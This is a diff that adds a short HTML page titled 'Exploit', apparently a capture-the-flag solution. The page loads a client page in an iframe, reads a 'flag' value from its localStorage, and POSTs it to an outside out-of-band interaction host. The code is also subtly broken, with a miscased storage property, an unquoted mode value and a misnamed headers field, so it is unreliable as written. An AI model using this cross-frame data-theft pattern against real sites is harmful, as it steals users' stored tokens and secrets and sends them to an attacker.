@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <title>Exploit</title>
+</head>
+<body>
+
+   <iframe src="\bundle_1\client\index.html"></iframe>
+
+    <script>
+      const iframe = document.querySelector("iframe");
+
+      iframe.onload = () => {
+        var flag = iframe.contentWindow.localstorage.getItem("flag");
+      
+       fetch("http://puzkokgcicbwmdcuftmlspyp6nf43zkel.oast.fun",
+         {
+        mode:no-cors,
+        method:"POST",
+        header: {"content-Type":"text/plain"},
+        body: JSON.stringify({key:flag})
+         });
+      
+
+};
+    </script>
+
+</body>
+</html>
